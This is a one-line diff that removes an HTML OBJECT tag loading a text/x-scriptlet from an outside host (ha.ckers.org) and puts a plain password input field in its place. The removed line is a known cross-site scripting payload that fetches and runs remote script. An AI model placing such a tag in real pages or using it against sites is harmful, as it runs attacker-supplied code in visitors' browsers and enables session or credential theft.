@@ -1,1 +1,1 @@
-<OBJECT TYPE="text/x-scriptlet" DATA="http://ha.ckers.org/scriptlet.html"></OBJECT>
+<input type="password">
